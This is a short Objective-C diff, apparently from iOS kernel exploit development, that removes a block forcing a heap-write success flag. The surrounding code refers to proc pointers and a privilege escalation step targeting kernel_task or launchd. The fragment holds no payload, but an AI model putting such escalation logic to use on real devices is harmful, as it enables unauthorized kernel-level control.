@@ -1716,13 +1716,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self append:@"B1b SKIP no proc pointer"];
     }
 
-    // v79: heap write proven by v78 — force heapWriteOK if B1b succeeded or
-    // if we trust the v78 result (F2-B status=0 match=1 at proc+0x560).
-    if (!heapWriteOK) {
-        [self append:@"B1b FORCE heapWriteOK=1 (proven by v78 run)"];
-        heapWriteOK = YES;
-    }
-
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
     NSString *targetName = @"none";
